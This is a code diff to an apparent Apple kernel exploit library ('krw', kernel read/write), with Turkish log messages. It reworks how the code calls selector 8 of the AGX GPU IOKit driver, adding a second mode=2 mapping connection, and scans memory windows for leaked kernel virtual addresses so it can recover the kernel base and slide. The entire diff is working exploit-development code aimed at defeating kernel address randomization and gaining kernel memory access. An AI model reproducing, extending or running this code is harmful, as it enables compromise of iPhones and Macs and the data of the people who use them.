@@ -9,6 +9,7 @@
 
 static io_connect_t gConn = 0;
 static io_connect_t gAgxConn = 0;
+static io_connect_t gAgxMode2Conn = 0;
 static uint32_t gCtrlSid = 0;
 static uint32_t gF1Sid = 0;
 static IOSurfaceRef gSurf = NULL;
@@ -21,6 +22,8 @@ static id<MTLComputePipelineState> gRd64Pso = nil;
 static uint64_t gAgxVa = 0;
 static uint64_t gRawGpuVa = 0;
 static uint64_t gAgxSpan = 0;
+static uint64_t gMode2GpuVa = 0;
+static uint64_t gMode2Span = 0;
 
 static const krw_provider_t *gCustomProvider = NULL;
 static krw_log_callback_t gKrwLogCb = NULL;
@@ -194,45 +197,46 @@ static io_service_t find_agx_service(const char **out_name) {
     return 0;
 }
 
-static void probe_agx_sel8_variants(io_connect_t ac, const char *svcName, uint32_t sid) {
-    const uint32_t tags[] = { 0x82, 0x80, 0x81, 0x83, 0x0, 0x1 };
-    const uint32_t modes[] = { 0, 1, 2 };
+static uint64_t invoke_agx_sel8_on_conn(io_connect_t ac,
+                                        uint32_t tag,
+                                        uint32_t mode,
+                                        uint32_t sid,
+                                        uint64_t *out_span,
+                                        kern_return_t *out_kr) {
+    if (out_span) *out_span = 0;
+    if (out_kr) *out_kr = KERN_FAILURE;
+    if (!ac) return 0;
 
-    for (size_t ti = 0; ti < sizeof(tags) / sizeof(tags[0]); ti++) {
-        for (size_t mi = 0; mi < sizeof(modes) / sizeof(modes[0]); mi++) {
-            if (ti == 0 && mi == 0) continue; /* temel (0x82, 0) zaten ana çağrıda deneniyor */
-
-            uint8_t *in = calloc(1, 0x100);
-            uint8_t *out_buf = calloc(1, 0x1000);
-            if (!in || !out_buf) {
-                free(in);
-                free(out_buf);
-                return;
-            }
-
-            *(uint32_t *)(in + 0x00) = tags[ti];
-            *(uint32_t *)(in + 0x34) = modes[mi];
-            *(uint32_t *)(in + 0x38) = sid;
-
-            size_t osz = 0x1000;
-            kern_return_t kr = IOConnectCallMethod(ac, 8, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
-            uint64_t ga = *(uint64_t *)(out_buf + 0x00);
-            uint64_t sp = *(uint64_t *)(out_buf + 0x28);
-
-            if (kr == KERN_SUCCESS || ga != 0 || sp != 0) {
-                observer_log(@"AGX varyant: svc=%s tag=0x%x mode=%u -> kr=0x%x osz=0x%zx ga=0x%llx span=0x%llx",
-                             svcName, tags[ti], modes[mi], kr, osz, ga, sp);
-            }
-
-            free(in);
-            free(out_buf);
-        }
+    uint8_t *in = calloc(1, 0x100);
+    uint8_t *out_buf = calloc(1, 0x1000);
+    if (!in || !out_buf) {
+        free(in);
+        free(out_buf);
+        return 0;
     }
+
+    *(uint32_t *)(in + 0x00) = tag;
+    *(uint32_t *)(in + 0x34) = mode;
+    *(uint32_t *)(in + 0x38) = sid;
+
+    size_t osz = 0x1000;
+    kern_return_t kr = IOConnectCallMethod(ac, 8, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
+    uint64_t ga = *(uint64_t *)(out_buf + 0x00);
+    uint64_t sp = *(uint64_t *)(out_buf + 0x28);
+
+    free(in);
+    free(out_buf);
+
+    if (out_kr) *out_kr = kr;
+    if (out_span) *out_span = sp;
+    return (kr == KERN_SUCCESS) ? ga : 0;
 }
 
 static uint64_t agx_map(uint32_t sid, io_connect_t *out_ac, uint64_t *out_span, int *out_err) {
     *out_ac = 0;
     *out_span = 0;
+    gMode2GpuVa = 0;
+    gMode2Span = 0;
 
     const char *svcName = "none";
     io_service_t agx = find_agx_service(&svcName);
@@ -244,49 +248,53 @@ static uint64_t agx_map(uint32_t sid, io_connect_t *out_ac, uint64_t *out_span, 
 
     io_connect_t ac = 0;
     kern_return_t kr = IOServiceOpen(agx, mach_task_self(), 1, &ac);
-    IOObjectRelease(agx);
     if (kr != KERN_SUCCESS) {
+        IOObjectRelease(agx);
         observer_log(@"IOServiceOpen(%s) başarısız: kr=0x%x", svcName, kr);
         if (out_err) *out_err = -21;
         return 0;
     }
 
-    uint8_t *in = calloc(1, 0x100);
-    uint8_t *out_buf = calloc(1, 0x1000);
-    if (!in || !out_buf) {
-        free(in);
-        free(out_buf);
-        IOServiceClose(ac);
-        if (out_err) *out_err = -22;
-        return 0;
+    uint64_t sp0 = 0;
+    kern_return_t kr0 = KERN_FAILURE;
+    uint64_t ga0 = invoke_agx_sel8_on_conn(ac, 0x82, 0, sid, &sp0, &kr0);
+    observer_log(@"AGX map yanıtı: svc=%s sel=8 mode=0 kr=0x%x ga=0x%llx span=0x%llx",
+                 svcName, kr0, ga0, sp0);
+
+    /* mode=2 için ayrı IOServiceOpen bağlantısı açıp tag=0x82, mode=2 ile eşlemeyi al */
+    io_connect_t ac2 = 0;
+    kern_return_t openKr2 = IOServiceOpen(agx, mach_task_self(), 1, &ac2);
+    IOObjectRelease(agx);
+    if (openKr2 == KERN_SUCCESS && ac2 != 0) {
+        uint64_t sp2 = 0;
+        kern_return_t kr2 = KERN_FAILURE;
+        uint64_t ga2 = invoke_agx_sel8_on_conn(ac2, 0x82, 2, sid, &sp2, &kr2);
+        observer_log(@"AGX mode=2 eşleme: svc=%s sel=8 kr=0x%x ga2=0x%llx span2=0x%llx",
+                     svcName, kr2, ga2, sp2);
+        if (kr2 == KERN_SUCCESS && ga2 != 0) {
+            gAgxMode2Conn = ac2;
+            gMode2GpuVa = ga2;
+            gMode2Span = sp2;
+        } else {
+            IOServiceClose(ac2);
+        }
     }
 
-    *(uint32_t *)(in + 0x00) = 0x82;
-    *(uint32_t *)(in + 0x34) = 0;
-    *(uint32_t *)(in + 0x38) = sid;
-
-    size_t osz = 0x1000;
-    kr = IOConnectCallMethod(ac, 8, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
-    uint64_t ga = *(uint64_t *)(out_buf + 0x00);
-    uint64_t sp = *(uint64_t *)(out_buf + 0x28);
-
-    free(in);
-    free(out_buf);
-
-    observer_log(@"AGX map yanıtı: svc=%s sel=8 kr=0x%x osz=0x%zx ga=0x%llx span=0x%llx",
-                 svcName, kr, osz, ga, sp);
-
-    probe_agx_sel8_variants(ac, svcName, sid);
-
-    if (kr != KERN_SUCCESS || ga == 0) {
+    if (kr0 != KERN_SUCCESS || ga0 == 0) {
         IOServiceClose(ac);
+        if (gAgxMode2Conn) {
+            IOServiceClose(gAgxMode2Conn);
+            gAgxMode2Conn = 0;
+            gMode2GpuVa = 0;
+            gMode2Span = 0;
+        }
         if (out_err) *out_err = -23;
         return 0;
     }
 
     *out_ac = ac;
-    *out_span = sp;
-    return ga;
+    *out_span = sp0;
+    return ga0;
 }
 
 static bool create_read_pipeline(void) {
@@ -351,6 +359,7 @@ static void scan_delta_window(int64_t startDelta,
                              int64_t endDelta,
                              int64_t step,
                              const char *tag,
+                             uint64_t activeGpuVa,
                              uint32_t maxLoggedNonZero,
                              uint64_t *outKvaCandidate) {
     uint64_t samples = 0;
@@ -386,10 +395,13 @@ static void scan_delta_window(int64_t startDelta,
                 loggedNonZero++;
                 uint32_t lo32 = (uint32_t)(val & 0xFFFFFFFFULL);
                 uint32_t hi32 = (uint32_t)(val >> 32);
-                uint64_t lo48 = val & 0xFFFFFFFFFFFFULL;
-                observer_log(@"[%s] NonZero[%u/%llu] delta=0x%llx val=0x%llx lo32=0x%x hi32=0x%x lo48=0x%llx",
+                int64_t m0Delta = (int64_t)val - (int64_t)gRawGpuVa;
+                int64_t m2Delta = (gMode2GpuVa != 0) ? ((int64_t)val - (int64_t)gMode2GpuVa) : 0;
+                observer_log(@"[%s] NonZero[%u/%llu] delta=0x%llx val=0x%llx lo32=0x%x hi32=0x%x dM0=0x%llx dM2=0x%llx",
                              tag, loggedNonZero, nonZeroSamples,
-                             (uint64_t)delta, val, lo32, hi32, lo48);
+                             (uint64_t)delta, val, lo32, hi32,
+                             (unsigned long long)m0Delta,
+                             (unsigned long long)m2Delta);
             }
         }
 
@@ -399,8 +411,8 @@ static void scan_delta_window(int64_t startDelta,
             (untagged < 0xFFFFFFFFFFFF0000ULL) &&
             ((untagged & 0x7ULL) == 0)) {
             uint64_t cand = untagged - (uint64_t)delta;
-            observer_log(@"[%s] KVA adayı yakalandı! delta=0x%llx val=0x%llx untagged=0x%llx base=0x%llx",
-                         tag, delta, val, untagged, cand);
+            observer_log(@"[%s] KVA adayı yakalandı! (gpuVa=0x%llx) delta=0x%llx val=0x%llx untagged=0x%llx base=0x%llx",
+                         tag, activeGpuVa, delta, val, untagged, cand);
             *outKvaCandidate = cand;
         }
     }
@@ -415,8 +427,18 @@ static void scan_delta_window(int64_t startDelta,
 static uint64_t observe_kva_candidates(void) {
     uint64_t kvaCandidate = 0;
 
-    scan_delta_window(0x18000, 0x180c0, 0x8, "win18k", 24, &kvaCandidate);
-    scan_delta_window(0x37fe0, 0x38040, 0x8, "win38k", 24, &kvaCandidate);
+    if (gMode2GpuVa != 0) {
+        observer_log(@"Aktif eşleme mode=2 tabanına geçirildi: mode2_ga=0x%llx (mode0_ga=0x%llx)",
+                     gMode2GpuVa, gRawGpuVa);
+        gAgxVa = gMode2GpuVa;
+        scan_delta_window(0x18000, 0x180c0, 0x8, "m2:win18k", 24, gMode2GpuVa, &kvaCandidate);
+        scan_delta_window(0x37fe0, 0x38040, 0x8, "m2:win38k", 24, gMode2GpuVa, &kvaCandidate);
+    } else {
+        observer_log(@"mode=2 eşlemesi alınamadı; mode=0 (0x%llx) ile devam ediliyor.", gRawGpuVa);
+        gAgxVa = gRawGpuVa;
+        scan_delta_window(0x18000, 0x180c0, 0x8, "m0:win18k", 24, gRawGpuVa, &kvaCandidate);
+        scan_delta_window(0x37fe0, 0x38040, 0x8, "m0:win38k", 24, gRawGpuVa, &kvaCandidate);
+    }
 
     return kvaCandidate;
 }
@@ -506,7 +528,7 @@ int krw_init(void) {
         return agxErr;
     }
 
-    gAgxVa = gRawGpuVa;
+    gAgxVa = (gMode2GpuVa != 0) ? gMode2GpuVa : gRawGpuVa;
     uint64_t observedKva = observe_kva_candidates();
     if (!verify_kernel_va_range(observedKva)) {
         return KRW_ERR_NO_KVA_LEAK;
@@ -573,6 +595,10 @@ void krw_cleanup(void) {
     gQueue = nil;
     gDev = nil;
 
+    if (gAgxMode2Conn) {
+        IOServiceClose(gAgxMode2Conn);
+        gAgxMode2Conn = 0;
+    }
     if (gAgxConn) {
         IOServiceClose(gAgxConn);
         gAgxConn = 0;
@@ -586,6 +612,8 @@ void krw_cleanup(void) {
     gAgxVa = 0;
     gRawGpuVa = 0;
     gAgxSpan = 0;
+    gMode2GpuVa = 0;
+    gMode2Span = 0;
     gKernelBase = 0;
     gKernelSlide = 0;
 }
